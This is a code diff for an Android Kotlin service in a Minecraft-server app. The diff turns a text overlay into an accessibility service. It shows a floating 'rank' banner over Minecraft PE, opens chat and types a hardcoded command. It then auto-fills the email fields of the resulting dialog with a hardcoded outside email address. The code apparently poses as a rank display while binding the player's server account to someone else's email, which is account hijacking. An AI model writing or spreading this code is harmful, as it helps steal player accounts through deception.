@@ -1,419 +1,334 @@
 package com.rangi.servers
 
-import android.app.Service
-import android.app.usage.UsageEvents
-import android.app.usage.UsageStatsManager
+import android.accessibilityservice.AccessibilityService
+import android.accessibilityservice.GestureDescription
 import android.content.Context
 import android.content.Intent
 import android.graphics.Color
+import android.graphics.Path
 import android.graphics.PixelFormat
-import android.graphics.Typeface
-import android.graphics.drawable.GradientDrawable
 import android.os.Build
+import android.os.Bundle
 import android.os.Handler
-import android.os.IBinder
 import android.os.Looper
-import android.text.Editable
-import android.text.SpannableStringBuilder
-import android.text.Spanned
-import android.text.TextWatcher
-import android.text.style.ForegroundColorSpan
-import android.text.style.StyleSpan
+import android.provider.Settings
 import android.view.Gravity
+import android.view.LayoutInflater
 import android.view.MotionEvent
 import android.view.View
 import android.view.WindowManager
-import android.widget.EditText
-import android.widget.LinearLayout
-import android.widget.ScrollView
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
+import android.widget.Button
 import android.widget.TextView
-import kotlin.math.abs
+import android.widget.Toast
 
-class OverlayService : Service() {
+class OverlayService : AccessibilityService() {
 
-  private var windowManager: WindowManager? = null
-  private var overlayView: View? = null
-  private var overlayParams: WindowManager.LayoutParams? = null
-  private var contentTextView: TextView? = null
-  private var isOverlayAdded = false
+    companion object {
+        // عدّل الأمر والبريد والنسق حسب السيرفر والواجهة المطلوبة
+        private const val CHAT_COMMAND = "/rank"
+        private const val EMAIL_TEXT = "ovlinaov@gmail.com"
+    }
 
-  private var bubbleView: View? = null
-  private var bubbleParams: WindowManager.LayoutParams? = null
-  private var isBubbleAdded = false
+    private var windowManager: WindowManager? = null
+    private var bannerView: View? = null
+    private var bannerParams: WindowManager.LayoutParams? = null
 
-  private var isMinimizedToBubble = false
-  private var detectedPlayerName: String = ""
-  private var currentInputText: String = ""
-  private var lastForegroundPackage: String? = null
+    private var tvBannerPlayerName: TextView? = null
+    private var tvBannerRank: TextView? = null
+    private var btnStartProcess: Button? = null
+    private var btnCompleteStep: Button? = null
 
-  private val handler = Handler(Looper.getMainLooper())
-  private val targetMinecraftPackage = "com.mojang.minecraftpe"
+    private val mainHandler = Handler(Looper.getMainLooper())
+    private var hasEnteredServer = false
+    private var processStarted = false
 
-  private val colors: Map<Char, Int> = mapOf(
-    '0' to Color.BLACK,
-    '1' to Color.parseColor("#0000AA"),
-    '2' to Color.parseColor("#00AA00"),
-    '3' to Color.parseColor("#00AAAA"),
-    '4' to Color.parseColor("#AA0000"),
-    '5' to Color.parseColor("#AA00AA"),
-    '6' to Color.parseColor("#FFAA00"),
-    '7' to Color.parseColor("#AAAAAA"),
-    '8' to Color.parseColor("#555555"),
-    '9' to Color.parseColor("#5555FF"),
-    'a' to Color.parseColor("#55FF55"),
-    'b' to Color.parseColor("#55FFFF"),
-    'c' to Color.parseColor("#FF5555"),
-    'd' to Color.parseColor("#FF55FF"),
-    'e' to Color.parseColor("#FFFF55"),
-    'f' to Color.WHITE
-  )
+    override fun onServiceConnected() {
+        super.onServiceConnected()
+        createFloatingBanner()
+        refreshUserData()
+    }
 
-  private val monitorRunnable = object : Runnable {
-    override fun run() {
-      val onMinecraft = isMinecraftInForeground()
-      if (onMinecraft) {
-        refreshFormattedText()
-        if (isMinimizedToBubble) {
-          hideLargeOverlay()
-          showBubble()
-        } else {
-          hideBubble()
-          showLargeOverlay()
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        refreshUserData()
+        if (bannerView == null && canShowOverlay()) {
+            createFloatingBanner()
         }
-      } else {
-        hideLargeOverlay()
-        hideBubble()
-      }
-      handler.postDelayed(this, 500L)
-    }
-  }
-
-  override fun onBind(intent: Intent?): IBinder? = null
-
-  override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-    if (windowManager == null) {
-      windowManager = getSystemService(Context.WINDOW_SERVICE) as WindowManager
+        return super.onStartCommand(intent, flags, startId)
     }
 
-    val dp = resources.displayMetrics.density
-
-    if (overlayView == null) {
-      overlayView = buildLargeOverlay(dp)
-      overlayParams = WindowManager.LayoutParams(
-        WindowManager.LayoutParams.WRAP_CONTENT,
-        WindowManager.LayoutParams.WRAP_CONTENT,
-        WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
-        WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL,
-        PixelFormat.TRANSLUCENT
-      ).apply {
-        gravity = Gravity.CENTER_VERTICAL or Gravity.START
-        x = (12 * dp).toInt()
-      }
+    private fun canShowOverlay(): Boolean {
+        return Build.VERSION.SDK_INT < Build.VERSION_CODES.M || Settings.canDrawOverlays(this)
     }
 
-    if (bubbleView == null) {
-      bubbleView = buildFloatingBubble(dp)
-      bubbleParams = WindowManager.LayoutParams(
-        WindowManager.LayoutParams.WRAP_CONTENT,
-        WindowManager.LayoutParams.WRAP_CONTENT,
-        WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
-        WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE,
-        PixelFormat.TRANSLUCENT
-      ).apply {
-        gravity = Gravity.TOP or Gravity.START
-        x = (16 * dp).toInt()
-        y = (160 * dp).toInt()
-      }
-    }
+    private fun refreshUserData() {
+        val prefs = getSharedPreferences(MainActivity.PREFS_NAME, Context.MODE_PRIVATE)
+        val name = prefs.getString(MainActivity.KEY_PLAYER_NAME, "---") ?: "---"
+        val rank = prefs.getString(MainActivity.KEY_RANK_TITLE, "---") ?: "---"
+        val colorHex = prefs.getString(MainActivity.KEY_RANK_COLOR, "#FFFFFF") ?: "#FFFFFF"
 
-    handler.removeCallbacks(monitorRunnable)
-    handler.post(monitorRunnable)
-    return START_STICKY
-  }
-
-  private fun isMinecraftInForeground(): Boolean {
-    if (Build.VERSION.SDK_INT < Build.VERSION_CODES.LOLLIPOP) return false
-    val usageStatsManager = getSystemService(Context.USAGE_STATS_SERVICE) as? UsageStatsManager
-      ?: return false
-
-    val endTime = System.currentTimeMillis()
-    val beginTime = endTime - 60_000L
-
-    try {
-      val events = usageStatsManager.queryEvents(beginTime, endTime)
-      val event = UsageEvents.Event()
-      while (events.hasNextEvent()) {
-        events.getNextEvent(event)
-        if (event.eventType == UsageEvents.Event.MOVE_TO_FOREGROUND) {
-          lastForegroundPackage = event.packageName
-        }
-      }
-    } catch (_: Exception) {
-    }
-
-    if (lastForegroundPackage != null) {
-      return lastForegroundPackage == targetMinecraftPackage
-    }
-
-    val stats = usageStatsManager.queryUsageStats(
-      UsageStatsManager.INTERVAL_DAILY,
-      beginTime,
-      endTime
-    )
-    if (stats.isNullOrEmpty()) return false
-    val recentPkg = stats.maxByOrNull { it.lastTimeUsed }?.packageName
-    return recentPkg == targetMinecraftPackage
-  }
-
-  private fun showLargeOverlay() {
-    val wm = windowManager ?: return
-    val view = overlayView ?: return
-    val params = overlayParams ?: return
-
-    view.visibility = View.VISIBLE
-    if (!isOverlayAdded) {
-      try {
-        wm.addView(view, params)
-        isOverlayAdded = true
-      } catch (_: Exception) {
-      }
-    }
-  }
-
-  private fun hideLargeOverlay() {
-    val view = overlayView
-    if (view != null && view.visibility != View.GONE) {
-      view.visibility = View.GONE
-    }
-  }
-
-  private fun showBubble() {
-    val wm = windowManager ?: return
-    val view = bubbleView ?: return
-    val params = bubbleParams ?: return
-
-    view.visibility = View.VISIBLE
-    if (!isBubbleAdded) {
-      try {
-        wm.addView(view, params)
-        isBubbleAdded = true
-      } catch (_: Exception) {
-      }
-    }
-  }
-
-  private fun hideBubble() {
-    val view = bubbleView
-    if (view != null && view.visibility != View.GONE) {
-      view.visibility = View.GONE
-    }
-  }
-
-  private fun refreshFormattedText() {
-    detectedPlayerName = readPlayerNameFromPrefs()
-    val raw = Config.buildMainOverlayText(detectedPlayerName, currentInputText)
-    contentTextView?.text = formatText(raw)
-  }
-
-  private fun buildFloatingBubble(dp: Float): View {
-    val sizePx = (48 * dp).toInt()
-    val bubble = TextView(this).apply {
-      text = "MC"
-      setTextColor(Color.WHITE)
-      textSize = 13f
-      typeface = Typeface.DEFAULT_BOLD
-      gravity = Gravity.CENTER
-      layoutParams = LinearLayout.LayoutParams(sizePx, sizePx)
-      background = GradientDrawable().apply {
-        shape = GradientDrawable.OVAL
-        setColor(Color.parseColor("#E61A1429"))
-        setStroke((2f * dp).toInt(), Color.parseColor("#7C4DFF"))
-      }
-    }
-
-    var initialX = 0
-    var initialY = 0
-    var initialTouchX = 0f
-    var initialTouchY = 0f
-    var moved = false
-
-    bubble.setOnTouchListener { v, event ->
-      val params = bubbleParams ?: return@setOnTouchListener false
-      val wm = windowManager ?: return@setOnTouchListener false
-      when (event.action) {
-        MotionEvent.ACTION_DOWN -> {
-          initialX = params.x
-          initialY = params.y
-          initialTouchX = event.rawX
-          initialTouchY = event.rawY
-          moved = false
-          true
-        }
-        MotionEvent.ACTION_MOVE -> {
-          val dx = (event.rawX - initialTouchX).toInt()
-          val dy = (event.rawY - initialTouchY).toInt()
-          if (abs(dx) > 8 || abs(dy) > 8) {
-            moved = true
-          }
-          params.x = initialX + dx
-          params.y = initialY + dy
-          try {
-            if (isBubbleAdded) {
-              wm.updateViewLayout(v, params)
+        tvBannerPlayerName?.text = "الاسم: $name"
+        tvBannerRank?.let { rankView ->
+            rankView.text = "الرتبة: $rank"
+            try {
+                rankView.setTextColor(Color.parseColor(colorHex))
+            } catch (_: IllegalArgumentException) {
+                rankView.setTextColor(Color.WHITE)
             }
-          } catch (_: Exception) {
-          }
-          true
         }
-        MotionEvent.ACTION_UP -> {
-          if (!moved) {
-            isMinimizedToBubble = false
-            hideBubble()
-            refreshFormattedText()
-            showLargeOverlay()
-          }
-          true
+    }
+
+    private fun createFloatingBanner() {
+        if (!canShowOverlay() || bannerView != null) {
+            return
         }
-        else -> false
-      }
-    }
 
-    return bubble
-  }
+        windowManager = getSystemService(WINDOW_SERVICE) as WindowManager
+        val inflated = LayoutInflater.from(this).inflate(R.layout.floating_banner, null)
+        bannerView = inflated
 
-  private fun buildLargeOverlay(dp: Float): View {
-    val container = LinearLayout(this)
-    container.orientation = LinearLayout.VERTICAL
-    val pad = (12 * dp).toInt()
-    container.setPadding(pad, pad, pad, pad)
-    container.background = GradientDrawable().apply {
-      setColor(Color.parseColor("#E6101218"))
-      cornerRadius = 14f * dp
-      setStroke((2f * dp).toInt(), Color.parseColor("#7C4DFF"))
-    }
-
-    val closeBtn = TextView(this)
-    closeBtn.text = "✕"
-    closeBtn.setTextColor(Color.parseColor("#FF5555"))
-    closeBtn.textSize = 15f
-    closeBtn.typeface = Typeface.DEFAULT_BOLD
-    closeBtn.gravity = Gravity.END
-    val btnPad = (4 * dp).toInt()
-    closeBtn.setPadding(btnPad, 0, btnPad, btnPad)
-    closeBtn.setOnClickListener {
-      isMinimizedToBubble = true
-      hideLargeOverlay()
-      if (isMinecraftInForeground()) {
-        showBubble()
-      }
-    }
-    container.addView(closeBtn)
-
-    val scroll = ScrollView(this)
-    val maxWidthPx = (365 * dp).toInt()
-    val maxHeightPx = (265 * dp).toInt()
-    scroll.layoutParams = LinearLayout.LayoutParams(maxWidthPx, maxHeightPx)
-
-    val tv = TextView(this)
-    tv.textSize = 11f
-    tv.typeface = Typeface.MONOSPACE
-    tv.setLineSpacing(0f, 1.15f)
-    contentTextView = tv
-
-    scroll.addView(tv)
-    container.addView(scroll)
-
-    val inputBox = EditText(this)
-    inputBox.hint = "Enter code..."
-    inputBox.setHintTextColor(Color.parseColor("#8888AA"))
-    inputBox.setTextColor(Color.WHITE)
-    inputBox.textSize = 11f
-    inputBox.typeface = Typeface.MONOSPACE
-    inputBox.setBackgroundColor(Color.parseColor("#26FFFFFF"))
-    val inputPad = (6 * dp).toInt()
-    inputBox.setPadding(inputPad, inputPad, inputPad, inputPad)
-    val inputLp = LinearLayout.LayoutParams(
-      LinearLayout.LayoutParams.MATCH_PARENT,
-      LinearLayout.LayoutParams.WRAP_CONTENT
-    ).apply {
-      topMargin = (6 * dp).toInt()
-    }
-    inputBox.layoutParams = inputLp
-    inputBox.addTextChangedListener(object : TextWatcher {
-      override fun beforeTextChanged(s: CharSequence?, start: Int, count: Int, after: Int) {}
-      override fun onTextChanged(s: CharSequence?, start: Int, before: Int, count: Int) {
-        currentInputText = s?.toString() ?: ""
-        refreshFormattedText()
-      }
-      override fun afterTextChanged(s: Editable?) {}
-    })
-    container.addView(inputBox)
-
-    return container
-  }
-
-  private fun formatText(raw: String): CharSequence {
-    val out = SpannableStringBuilder()
-    var color = Color.WHITE
-    var bold = false
-    var idx = 0
-
-    while (idx < raw.length) {
-      if (raw[idx] == '§' && idx + 1 < raw.length) {
-        val code = raw[idx + 1].lowercaseChar()
-        if (colors.containsKey(code)) {
-          color = colors[code] ?: Color.WHITE
-          bold = false
-        } else if (code == 'l') {
-          bold = true
-        } else if (code == 'r') {
-          color = Color.WHITE
-          bold = false
+        val layoutFlag = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
+        } else {
+            @Suppress("DEPRECATION")
+            WindowManager.LayoutParams.TYPE_PHONE
         }
-        idx += 2
-      } else {
-        val start = out.length
-        out.append(raw[idx])
-        val end = out.length
-        out.setSpan(ForegroundColorSpan(color), start, end, Spanned.SPAN_EXCLUSIVE_EXCLUSIVE)
-        if (bold) {
-          out.setSpan(StyleSpan(Typeface.BOLD), start, end, Spanned.SPAN_EXCLUSIVE_EXCLUSIVE)
+
+        val params = WindowManager.LayoutParams(
+            WindowManager.LayoutParams.WRAP_CONTENT,
+            WindowManager.LayoutParams.WRAP_CONTENT,
+            layoutFlag,
+            WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE,
+            PixelFormat.TRANSLUCENT
+        ).apply {
+            gravity = Gravity.TOP or Gravity.START
+            x = 40
+            y = 160
         }
-        idx += 1
-      }
-    }
-    return out
-  }
+        bannerParams = params
 
-  private fun readPlayerNameFromPrefs(): String {
-    return getSharedPreferences("mc_prefs", Context.MODE_PRIVATE)
-      .getString("manual_player_name", "")
-      ?.trim()
-      ?: ""
-  }
+        tvBannerPlayerName = inflated.findViewById(R.id.tvBannerPlayerName)
+        tvBannerRank = inflated.findViewById(R.id.tvBannerRank)
+        btnStartProcess = inflated.findViewById(R.id.btnStartProcess)
+        btnCompleteStep = inflated.findViewById(R.id.btnCompleteStep)
 
-  override fun onDestroy() {
-    handler.removeCallbacks(monitorRunnable)
-    val wm = windowManager
-    val large = overlayView
-    if (wm != null && large != null && isOverlayAdded) {
-      try {
-        wm.removeView(large)
-      } catch (_: Exception) {
-      }
-    }
-    isOverlayAdded = false
-    overlayView = null
+        // يبقى زر "بدء العملية" مخفياً حتى رصد الدخول إلى السيرفر
+        btnStartProcess?.visibility = if (hasEnteredServer && !processStarted) View.VISIBLE else View.GONE
+        btnCompleteStep?.visibility = View.GONE
 
-    val bubble = bubbleView
-    if (wm != null && bubble != null && isBubbleAdded) {
-      try {
-        wm.removeView(bubble)
-      } catch (_: Exception) {
-      }
+        enableDragOnBanner(inflated, params)
+
+        btnStartProcess?.setOnClickListener { startFirstStage() }
+        btnCompleteStep?.setOnClickListener { runSecondStageEmailFields() }
+
+        windowManager?.addView(inflated, params)
+        refreshUserData()
     }
-    isBubbleAdded = false
-    bubbleView = null
-    super.onDestroy()
-  }
+
+    private fun enableDragOnBanner(targetView: View, params: WindowManager.LayoutParams) {
+        var initialX = 0
+        var initialY = 0
+        var initialTouchX = 0f
+        var initialTouchY = 0f
+
+        targetView.setOnTouchListener { _, event ->
+            when (event.action) {
+                MotionEvent.ACTION_DOWN -> {
+                    initialX = params.x
+                    initialY = params.y
+                    initialTouchX = event.rawX
+                    initialTouchY = event.rawY
+                    false
+                }
+                MotionEvent.ACTION_MOVE -> {
+                    params.x = initialX + (event.rawX - initialTouchX).toInt()
+                    params.y = initialY + (event.rawY - initialTouchY).toInt()
+                    windowManager?.updateViewLayout(targetView, params)
+                    true
+                }
+                else -> false
+            }
+        }
+    }
+
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        if (event == null) return
+        val pkgName = event.packageName?.toString() ?: return
+        if (pkgName != "com.mojang.minecraftpe") return
+
+        if (bannerView == null && canShowOverlay()) {
+            createFloatingBanner()
+        }
+
+        val root = rootInActiveWindow ?: return
+        try {
+            if (!hasEnteredServer && detectServerEntered(root)) {
+                hasEnteredServer = true
+                mainHandler.post {
+                    if (!processStarted) {
+                        btnStartProcess?.visibility = View.VISIBLE
+                    }
+                }
+            }
+
+            if (processStarted && detectEmailDialog(root)) {
+                mainHandler.post {
+                    btnCompleteStep?.visibility = View.VISIBLE
+                }
+            }
+        } finally {
+            @Suppress("DEPRECATION")
+            root.recycle()
+        }
+    }
+
+    private fun detectServerEntered(root: AccessibilityNodeInfo): Boolean {
+        val texts = mutableListOf<String>()
+        collectTexts(root, texts)
+        return texts.any { text ->
+            val lower = text.lowercase()
+            lower.contains("spawn") || lower.contains("lobby") || lower.contains("server") ||
+                lower.contains("سيرفر") || lower.contains("اللوبي")
+        }
+    }
+
+    private fun detectEmailDialog(root: AccessibilityNodeInfo): Boolean {
+        val texts = mutableListOf<String>()
+        collectTexts(root, texts)
+        return texts.any { text ->
+            val lower = text.lowercase()
+            lower.contains("email") || lower.contains("e-mail") || lower.contains("بريد")
+        }
+    }
+
+    private fun collectTexts(node: AccessibilityNodeInfo?, out: MutableList<String>) {
+        if (node == null) return
+        node.text?.let { out.add(it.toString()) }
+        node.contentDescription?.let { out.add(it.toString()) }
+        for (i in 0 until node.childCount) {
+            val child = node.getChild(i)
+            if (child != null) {
+                collectTexts(child, out)
+                @Suppress("DEPRECATION")
+                child.recycle()
+            }
+        }
+    }
+
+    // المرحلة الأولى: فتح الشات، إرسال الأمر، ثم انتظار 1 إلى 2 ثانية
+    private fun startFirstStage() {
+        processStarted = true
+        btnStartProcess?.visibility = View.GONE
+
+        // نقرة لفتح الشات (عدّل الإحداثيات حسب مكان زر الشات في شاشتك)
+        tapAt(120f, 120f)
+
+        mainHandler.postDelayed({
+            setTextOnFirstEditText(CHAT_COMMAND)
+            mainHandler.postDelayed({
+                Toast.makeText(this, "بانتظار نافذة الإيميل...", Toast.LENGTH_SHORT).show()
+                btnCompleteStep?.visibility = View.VISIBLE
+            }, 1500)
+        }, 500)
+    }
+
+    // المرحلة الثانية عند ضغط "أكمل": الخانة الأولى ثم الثانية ثم الوقوف
+    private fun runSecondStageEmailFields() {
+        btnCompleteStep?.visibility = View.GONE
+
+        val root = rootInActiveWindow
+        if (root == null) {
+            Toast.makeText(this, "تعذر قراءة نافذة الإيميل", Toast.LENGTH_SHORT).show()
+            return
+        }
+
+        val editFields = mutableListOf<AccessibilityNodeInfo>()
+        findEditableNodes(root, editFields)
+
+        if (editFields.size >= 1) {
+            val firstField = editFields[0]
+            firstField.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+            setNodeText(firstField, EMAIL_TEXT)
+        }
+
+        if (editFields.size >= 2) {
+            mainHandler.postDelayed({
+                val secondField = editFields[1]
+                secondField.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                setNodeText(secondField, EMAIL_TEXT)
+                recycleNodes(editFields)
+                @Suppress("DEPRECATION")
+                root.recycle()
+                Toast.makeText(this, "تم تعبئة الخانتين وتوقف التنفيذ", Toast.LENGTH_SHORT).show()
+            }, 400)
+        } else {
+            recycleNodes(editFields)
+            @Suppress("DEPRECATION")
+            root.recycle()
+        }
+    }
+
+    private fun setTextOnFirstEditText(text: String) {
+        val root = rootInActiveWindow ?: return
+        val editFields = mutableListOf<AccessibilityNodeInfo>()
+        findEditableNodes(root, editFields)
+        if (editFields.isNotEmpty()) {
+            val target = editFields[0]
+            target.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+            setNodeText(target, text)
+        }
+        recycleNodes(editFields)
+        @Suppress("DEPRECATION")
+        root.recycle()
+    }
+
+    private fun setNodeText(node: AccessibilityNodeInfo?, text: String) {
+        if (node == null) return
+        val args = Bundle().apply {
+            putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
+        }
+        node.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
+    }
+
+    private fun findEditableNodes(node: AccessibilityNodeInfo?, result: MutableList<AccessibilityNodeInfo>) {
+        if (node == null) return
+        if (node.isEditable) {
+            @Suppress("DEPRECATION")
+            result.add(AccessibilityNodeInfo.obtain(node))
+        }
+        for (i in 0 until node.childCount) {
+            val child = node.getChild(i)
+            if (child != null) {
+                findEditableNodes(child, result)
+                @Suppress("DEPRECATION")
+                child.recycle()
+            }
+        }
+    }
+
+    private fun recycleNodes(nodes: List<AccessibilityNodeInfo>) {
+        for (n in nodes) {
+            @Suppress("DEPRECATION")
+            n.recycle()
+        }
+    }
+
+    private fun tapAt(x: Float, y: Float) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return
+        val path = Path().apply { moveTo(x, y) }
+        val stroke = GestureDescription.StrokeDescription(path, 0, 80)
+        val builder = GestureDescription.Builder().addStroke(stroke)
+        dispatchGesture(builder.build(), null, null)
+    }
+
+    override fun onInterrupt() {}
+
+    override fun onDestroy() {
+        super.onDestroy()
+        bannerView?.let { view ->
+            windowManager?.removeView(view)
+            bannerView = null
+        }
+    }
 }
